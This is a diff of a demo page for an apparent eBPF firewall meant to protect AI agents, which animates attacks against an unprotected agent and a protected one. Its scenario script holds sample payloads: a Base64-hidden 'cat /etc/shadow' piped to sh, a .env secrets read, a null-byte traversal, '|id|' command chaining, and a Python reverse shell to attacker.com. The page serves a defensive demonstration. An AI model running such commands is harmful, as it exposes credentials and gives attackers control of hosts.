+          <span id="stamp-protected-text">Result: intercepted and neutralized (&lt;3.2ms)</span>
         </div>
+      </article>
+    </section>
 
-        <!-- Result Stamp -->
-        <div id="stamp-protected" class="p-3 rounded-lg bg-emerald-500/10 border border-emerald-500/30 text-center font-mono font-bold text-xs text-emerald-400 flex items-center justify-center space-x-2">
-          <i data-lucide="check-circle-2" class="w-4 h-4"></i>
-          <span id="stamp-protected-text">RESULT: INTERCEPTED & NEUTRALIZED (&lt;3.2ms)</span>
-        </div>
-
+    <!-- Capabilities Matrix Ledger -->
+    <section aria-labelledby="matrix-title">
+      <div class="section-head">
+        <h2 id="matrix-title">Core defense capabilities matrix</h2>
+        <span class="section-note">Linux kernel interceptor specification</span>
       </div>
 
-    </div>
-
-    <!-- ===================================================================== -->
-    <!-- 4. AT-A-GLANCE CAPABILITIES                                           -->
-    <!-- ===================================================================== -->
-    <div class="surface-card p-5 space-y-4">
-      <div class="flex items-center justify-between border-b border-zinc-800 pb-3 font-mono">
-        <h3 class="text-xs font-semibold text-zinc-200 flex items-center space-x-2 uppercase tracking-wider">
-          <i data-lucide="layers" class="w-3.5 h-3.5 text-emerald-400"></i>
-          <span>Core Defense Capabilities Matrix</span>
-        </h3>
-        <span class="text-xs text-zinc-500 hidden sm:inline">Linux Kernel Interceptor Spec</span>
+      <div class="matrix-wrap">
+        <table class="matrix-table">
+          <thead>
+            <tr>
+              <th scope="col">Capability</th>
+              <th scope="col">Unprotected agent</th>
+              <th scope="col">TrueIntent eBPF firewall</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td>
+                <span class="cap-name">
+                  <i data-lucide="binary" class="icon-sm" aria-hidden="true"></i>
+                  <span>Evasion decoding</span>
+                </span>
+              </td>
+              <td data-label="Unprotected" class="cell-error">Blind to encoded payloads</td>
+              <td data-label="TrueIntent" class="cell-accent">Base64, Hex and URL unmasked</td>
+            </tr>
+            <tr>
+              <td>
+                <span class="cap-name">
+                  <i data-lucide="lock" class="icon-sm" aria-hidden="true"></i>
+                  <span>Encrypted TLS wire</span>
+                </span>
+              </td>
+              <td data-label="Unprotected" class="cell-error">Opaque HTTPS tunnel</td>
+              <td data-label="TrueIntent" class="cell-accent">SSL_write memory tap</td>
+            </tr>
+            <tr>
+              <td>
+                <span class="cap-name">
+                  <i data-lucide="zap-off" class="icon-sm" aria-hidden="true"></i>
+                  <span>Action on attack</span>
+                </span>
+              </td>
+              <td data-label="Unprotected" class="cell-error">Subshell executes</td>
+              <td data-label="TrueIntent" class="cell-accent">Out-of-band TCP RST drop</td>
+            </tr>
+            <tr>
+              <td>
+                <span class="cap-name">
+                  <i data-lucide="timer" class="icon-sm" aria-hidden="true"></i>
+                  <span>Defense overhead</span>
+                </span>
+              </td>
+              <td data-label="Unprotected">Post-mortem logs only</td>
+              <td data-label="TrueIntent" class="cell-accent num">&lt;3.2ms wire cut</td>
+            </tr>
+          </tbody>
+        </table>
       </div>
-
-      <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3 font-mono">
-        
-        <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2">
-          <div class="flex items-center space-x-2 text-zinc-300">
-            <i data-lucide="binary" class="w-3.5 h-3.5 text-cyan-400"></i>
-            <span class="text-xs font-semibold uppercase">Evasion Decoding</span>
-          </div>
-          <div class="space-y-1 text-xs">
-            <div class="flex items-center justify-between p-2 rounded bg-rose-500/5 border border-rose-500/20 text-zinc-400">
-              <span>Unprotected:</span>
-              <span class="font-medium text-rose-400">Blind</span>
-            </div>
-            <div class="flex items-center justify-between p-2 rounded bg-emerald-500/5 border border-emerald-500/20 text-zinc-300">
-              <span>TrueIntent:</span>
-              <span class="font-medium text-emerald-400">100% Unmasked</span>
-            </div>
-          </div>
-        </div>
-
-        <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2">
-          <div class="flex items-center space-x-2 text-zinc-300">
-            <i data-lucide="lock" class="w-3.5 h-3.5 text-blue-400"></i>
-            <span class="text-xs font-semibold uppercase">Encrypted TLS Wire</span>
-          </div>
-          <div class="space-y-1 text-xs">
-            <div class="flex items-center justify-between p-2 rounded bg-rose-500/5 border border-rose-500/20 text-zinc-400">
-              <span>Unprotected:</span>
-              <span class="font-medium text-rose-400">Opaque HTTPS</span>
-            </div>
-            <div class="flex items-center justify-between p-2 rounded bg-emerald-500/5 border border-emerald-500/20 text-zinc-300">
-              <span>TrueIntent:</span>
-              <span class="font-medium text-emerald-400">SSL_write Tap</span>
-            </div>
-          </div>
-        </div>
-
-        <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2">
-          <div class="flex items-center space-x-2 text-zinc-300">
-            <i data-lucide="zap-off" class="w-3.5 h-3.5 text-amber-400"></i>
-            <span class="text-xs font-semibold uppercase">Action on Attack</span>
-          </div>
-          <div class="space-y-1 text-xs">
-            <div class="flex items-center justify-between p-2 rounded bg-rose-500/5 border border-rose-500/20 text-zinc-400">
-              <span>Unprotected:</span>
-              <span class="font-medium text-rose-400">Subshell Runs</span>
-            </div>
-            <div class="flex items-center justify-between p-2 rounded bg-emerald-500/5 border border-emerald-500/20 text-zinc-300">
-              <span>TrueIntent:</span>
-              <span class="font-medium text-emerald-400">TCP RST Drop</span>
-            </div>
-          </div>
-        </div>
-
-        <div class="p-3.5 rounded-xl bg-[#0a0a0d] border border-zinc-800 space-y-2">
-          <div class="flex items-center space-x-2 text-zinc-300">
-            <i data-lucide="timer" class="w-3.5 h-3.5 text-emerald-400"></i>
-            <span class="text-xs font-semibold uppercase">Defense Overhead</span>
-          </div>
-          <div class="space-y-1 text-xs">
-            <div class="flex items-center justify-between p-2 rounded bg-rose-500/5 border border-rose-500/20 text-zinc-400">
-              <span>Unprotected:</span>
-              <span class="font-medium text-zinc-500">Post-Mortem Logs</span>
-            </div>
-            <div class="flex items-center justify-between p-2 rounded bg-emerald-500/5 border border-emerald-500/20 text-zinc-300">
-              <span>TrueIntent:</span>
-              <span class="font-medium text-emerald-400">&lt;3.2ms Wire Cut</span>
-            </div>
-          </div>
-        </div>
-
-      </div>
-    </div>
-
+    </section>
   </main>
+
+  <footer class="site-footer">
+    <div class="container footer-inner">
+      <div class="color-legend" aria-label="Semantic color key">
+        <span class="legend-item"><span class="legend-swatch legend-swatch--safe" aria-hidden="true"></span>Allow / safe</span>
+        <span class="legend-item"><span class="legend-swatch legend-swatch--warn" aria-hidden="true"></span>Inspect / evasion</span>
+        <span class="legend-item"><span class="legend-swatch legend-swatch--error" aria-hidden="true"></span>Block / breach</span>
+      </div>
+      <div class="footer-links">
+        <a href="/">Live visualizer</a>
+      </div>
+    </div>
+  </footer>
 
   <script>
     lucide.createIcons();
@@ -545,78 +367,72 @@
 
     const SCENARIOS = {
       base64: {
-        payload: "echo Y2F0IC9ldGMvc2hhZG93 | base64 -d | sh",
+        payload: 'echo Y2F0IC9ldGMvc2hhZG93 | base64 -d | sh',
         unprotStep1: "Encoded 'cat /etc/shadow' in Base64",
-        unprotStep3: "Root auth hashes exfiltrated to attacker",
-        unprotBreach: "COMPROMISED",
-        unprotBytes: "LEAKED",
-        unprotStamp: "RESULT: CRITICAL LINUX ROOT HASHES LEAKED",
+        unprotStep3: 'Root auth hashes exfiltrated to attacker',
+        unprotBreach: 'Compromised',
+        unprotBytes: 'Leaked',
+        unprotStamp: 'Result: critical Linux root hashes leaked',
         protStep2: "Decoded: 'cat /etc/shadow' from Base64",
-        protBreach: "PROTECTED",
-        protBytes: "SAFE",
-        protStamp: "RESULT: BLOCKED IN MEMORY // ZERO DATA LEAK"
+        protBreach: 'Protected',
+        protBytes: 'Safe',
+        protStamp: 'Result: blocked in memory, zero data leak'
       },
       env: {
         payload: "read_file path='env/.env'",
-        unprotStep1: "Direct path reading API secret file",
-        unprotStep3: "GROK_API_KEY & AWS secrets dumped",
-        unprotBreach: "COMPROMISED",
-        unprotBytes: "EXPOSED",
-        unprotStamp: "RESULT: PRODUCTION API KEYS EXPOSED",
-        protStep2: "Blocked: Path matches forbidden pattern '.env'",
-        protBreach: "PROTECTED",
-        protBytes: "SAFE",
-        protStamp: "RESULT: ACCESS DENIED // SECRETS SAFE"
+        unprotStep1: 'Direct path reading API secret file',
+        unprotStep3: 'GROK_API_KEY and AWS secrets dumped',
+        unprotBreach: 'Compromised',
+        unprotBytes: 'Exposed',
+        unprotStamp: 'Result: production API keys exposed',
+        protStep2: "Blocked: path matches forbidden pattern '.env'",
+        protBreach: 'Protected',
+        protBytes: 'Safe',
+        protStamp: 'Result: access denied, secrets safe'
       },
       nullbyte: {
         payload: "read_file path='/etc/passwd%00.png'",
-        unprotStep1: "Null byte %00 path traversal disguise",
-        unprotStep3: "Kernel C library truncated at %00 -> read /etc/passwd",
-        unprotBreach: "COMPROMISED",
-        unprotBytes: "EXPOSED",
-        unprotStamp: "RESULT: SYSTEM PASSWD FILE EXPOSED",
-        protStep2: "Unmasked: Null byte stripped -> normalized '/etc/passwd'",
-        protBreach: "PROTECTED",
-        protBytes: "SAFE",
-        protStamp: "RESULT: TRAVERSAL BLOCKED BY eBPF GATE"
+        unprotStep1: 'Null byte %00 path traversal disguise',
+        unprotStep3: 'Kernel C library truncated at %00 and read /etc/passwd',
+        unprotBreach: 'Compromised',
+        unprotBytes: 'Exposed',
+        unprotStamp: 'Result: system passwd file exposed',
+        protStep2: "Unmasked: null byte stripped to normalized '/etc/passwd'",
+        protBreach: 'Protected',
+        protBytes: 'Safe',
+        protStamp: 'Result: traversal blocked by eBPF gate'
       },
       chaining: {
         payload: "execute_command cmd='/index.html|id|'",
-        unprotStep1: "Subshell delimiter injection probe",
+        unprotStep1: 'Subshell delimiter injection probe',
         unprotStep3: "Shell executed 'id' with full root permissions",
-        unprotBreach: "COMPROMISED",
-        unprotBytes: "HIJACKED",
-        unprotStamp: "RESULT: ROOT COMMAND EXECUTION ACHIEVED",
-        protStep2: "Flagged: Command chaining token '|id|' detected",
-        protBreach: "PROTECTED",
-        protBytes: "SAFE",
-        protStamp: "RESULT: COMMAND CHAIN DROPPED BEFORE EXEC"
+        unprotBreach: 'Compromised',
+        unprotBytes: 'Hijacked',
+        unprotStamp: 'Result: root command execution achieved',
+        protStep2: "Flagged: command chaining token '|id|' detected",
+        protBreach: 'Protected',
+        protBytes: 'Safe',
+        protStamp: 'Result: command chain dropped before exec'
       },
       reverse: {
-        payload: "python3 -c 'import socket; s.connect((\"attacker.com\", 8080))'",
-        unprotStep1: "Outbound socket reverse shell command",
-        unprotStep3: "Interactive remote bash shell attached to C2",
-        unprotBreach: "COMPROMISED",
-        unprotBytes: "TAKEOVER",
-        unprotStamp: "RESULT: CATASTROPHIC REMOTE HOST TAKEOVER",
-        protStep2: "Flagged: Reverse TCP socket spawn signature",
-        protBreach: "PROTECTED",
-        protBytes: "SAFE",
-        protStamp: "RESULT: SOCKET TERMINATED VIA TCP RST"
+        payload: 'python3 -c \'import socket; s.connect(("attacker.com", 8080))\'',
+        unprotStep1: 'Outbound socket reverse shell command',
+        unprotStep3: 'Interactive remote bash shell attached to C2',
+        unprotBreach: 'Compromised',
+        unprotBytes: 'Takeover',
+        unprotStamp: 'Result: catastrophic remote host takeover',
+        protStep2: 'Flagged: reverse TCP socket spawn signature',
+        protBreach: 'Protected',
+        protBytes: 'Safe',
+        protStamp: 'Result: socket terminated via TCP RST'
       }
     };
 
     function selectScenario(id) {
       activeScenarioId = id;
-
-      document.querySelectorAll('.scen-card').forEach(card => {
-        card.className = "scen-card p-3 rounded-xl bg-zinc-900/60 border border-zinc-800 text-left transition-colors cursor-pointer group hover:border-zinc-700 relative";
-      });
+      document.querySelectorAll('.scen-card').forEach(card => card.classList.remove('is-selected'));
       const activeCard = document.getElementById(`btn-card-${id}`);
-      if (activeCard) {
-        activeCard.className = "scen-card p-3 rounded-xl bg-zinc-800/90 border border-emerald-500/50 text-left transition-colors cursor-pointer group relative";
-      }
-
+      if (activeCard) activeCard.classList.add('is-selected');
       document.getElementById('active-payload-text').textContent = SCENARIOS[id].payload;
       updateScenarioViews(id);
     }
@@ -638,46 +454,33 @@
     function triggerVisualSimulation() {
       const btn = document.getElementById('btn-simulate');
       btn.disabled = true;
-      btn.innerHTML = `<i data-lucide="loader-2" class="w-3.5 h-3.5 animate-spin"></i><span>Simulating...</span>`;
+      btn.innerHTML = '<i data-lucide="loader-2" class="icon-sm icon-spin" aria-hidden="true"></i><span>Simulating…</span>';
       lucide.createIcons();
 
-      const unprotNodes = ['unprot-node-1', 'unprot-node-2', 'unprot-node-3'];
-      const protNodes = ['prot-node-1', 'prot-node-2', 'prot-node-3'];
+      const steps = ['unprot-node-1', 'unprot-node-2', 'unprot-node-3', 'prot-node-1', 'prot-node-2', 'prot-node-3'];
+      const reduced = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
 
-      unprotNodes.forEach(id => {
-        const el = document.getElementById(id);
-        el.style.opacity = '0.4';
-      });
-      protNodes.forEach(id => {
-        const el = document.getElementById(id);
-        el.style.opacity = '0.4';
-      });
+      if (reduced || typeof gsap === 'undefined') {
+        steps.forEach(id => { document.getElementById(id).style.opacity = '1'; });
+        btn.disabled = false;
+        btn.innerHTML = '<i data-lucide="play" class="icon-sm" aria-hidden="true"></i><span>Simulate attack</span>';
+        lucide.createIcons();
+        return;
+      }
+
+      steps.forEach(id => { document.getElementById(id).style.opacity = '0.35'; });
 
       const tl = gsap.timeline({
         onComplete: () => {
           btn.disabled = false;
-          btn.innerHTML = `<i data-lucide="play" class="w-3.5 h-3.5 fill-current"></i><span>Simulate Attack</span>`;
+          btn.innerHTML = '<i data-lucide="play" class="icon-sm" aria-hidden="true"></i><span>Simulate attack</span>';
           lucide.createIcons();
         }
       });
 
-      tl.to(['#unprot-node-1', '#prot-node-1'], {
-        opacity: 1,
-        duration: 0.35,
-        ease: 'power2.out'
-      });
-
-      tl.to(['#unprot-node-2', '#prot-node-2'], {
-        opacity: 1,
-        duration: 0.35,
-        ease: 'power2.out'
-      }, "+=0.25");
-
-      tl.to(['#unprot-node-3', '#prot-node-3'], {
-        opacity: 1,
-        duration: 0.35,
-        ease: 'power2.out'
-      }, "+=0.25");
+      tl.to(['#unprot-node-1', '#prot-node-1'], { opacity: 1, duration: 0.35, ease: 'power2.out' })
+        .to(['#unprot-node-2', '#prot-node-2'], { opacity: 1, duration: 0.35, ease: 'power2.out' }, '+=0.25')
+        .to(['#unprot-node-3', '#prot-node-3'], { opacity: 1, duration: 0.35, ease: 'power2.out' }, '+=0.25');
     }
 
     selectScenario('base64');
